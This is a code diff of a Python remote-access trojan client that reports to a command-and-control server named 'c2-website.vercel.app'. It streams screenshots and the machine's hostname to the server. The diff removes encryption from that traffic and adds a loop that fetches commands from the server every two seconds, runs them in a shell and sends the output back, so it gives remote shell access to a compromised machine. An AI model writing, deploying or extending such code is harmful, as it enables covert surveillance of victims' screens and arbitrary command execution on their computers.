@@ -9,32 +9,7 @@ import base64
 import io
 from PIL import ImageGrab
 import threading
-from cryptography.fernet import Fernet
-import json
-
-# Encryption key - KEEP THIS SECRET (32 url-safe base64-encoded bytes)
-ENCRYPTION_KEY = b'vQdJp8K9mN2qR5sT7vY0zB4cD6fG8hJ1lM3nP5rU9wX='
-cipher = Fernet(ENCRYPTION_KEY)
-
-def encrypt_data(data):
-    """Encrypt data before sending"""
-    try:
-        json_data = json.dumps(data)
-        encrypted = cipher.encrypt(json_data.encode())
-        return base64.b64encode(encrypted).decode()
-    except Exception as e:
-        print(f"Encryption error: {e}")
-        return None
-
-def decrypt_data(encrypted_data):
-    """Decrypt received data"""
-    try:
-        encrypted = base64.b64decode(encrypted_data)
-        decrypted = cipher.decrypt(encrypted)
-        return json.loads(decrypted.decode())
-    except Exception as e:
-        print(f"Decryption error: {e}")
-        return None
+import subprocess
 
 def get_public_ip():
     try:
@@ -107,9 +82,7 @@ def send_screenshot():
                 name = socket.gethostname()
                 url = 'https://c2-website.vercel.app/screenshot'
                 data = {'name': name, 'screenshot': screen_data}
-                encrypted = encrypt_data(data)
-                if encrypted:
-                    requests.post(url, json={'encrypted': encrypted}, timeout=2)
+                requests.post(url, json=data, timeout=2)
         except Exception as e:
             print(f"Screenshot send error: {e}")
         
@@ -117,6 +90,43 @@ def send_screenshot():
         elapsed = time.time() - start
         sleep_time = max(0, frame_time - elapsed)
         time.sleep(sleep_time)
+
+def execute_command(command):
+    try:
+        if platform.system() == 'Windows':
+            result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=30)
+        else:
+            result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=30)
+        
+        output = result.stdout if result.stdout else result.stderr
+        if not output:
+            output = f"Command executed (exit code: {result.returncode})"
+        return output
+    except subprocess.TimeoutExpired:
+        return "Error: Command timeout (30s limit)"
+    except Exception as e:
+        return f"Error: {str(e)}"
+
+def check_commands():
+    while True:
+        try:
+            name = socket.gethostname()
+            url = f'https://c2-website.vercel.app/get_command/{name}'
+            response = requests.get(url, timeout=5)
+            data = response.json()
+            
+            if data.get('command'):
+                command = data['command']
+                print(f"Executing: {command}")
+                output = execute_command(command)
+                
+                # Send output back
+                output_url = 'https://c2-website.vercel.app/command_output'
+                output_data = {'computer': name, 'output': output}
+                requests.post(output_url, json=output_data, timeout=5)
+        except Exception as e:
+            print(f"Command check error: {e}")
+        time.sleep(2)
 
 def connect():
     name = socket.gethostname()
@@ -142,10 +152,8 @@ def connect():
     }
     url = 'https://c2-website.vercel.app/connect'
     try:
-        encrypted = encrypt_data(data)
-        if encrypted:
-            response = requests.post(url, json={'encrypted': encrypted}, timeout=10)
-            print(f"Connected (encrypted): {response.json()}")
+        response = requests.post(url, json=data, timeout=10)
+        print(f"Connected: {response.json()}")
     except requests.exceptions.RequestException as e:
         print(f'Failed to connect: {e}')
 
@@ -153,6 +161,8 @@ if __name__ == '__main__':
     connect()
     screenshot_thread = threading.Thread(target=send_screenshot, daemon=True)
     screenshot_thread.start()
+    command_thread = threading.Thread(target=check_commands, daemon=True)
+    command_thread.start()
     while True:
         time.sleep(10)
         connect()
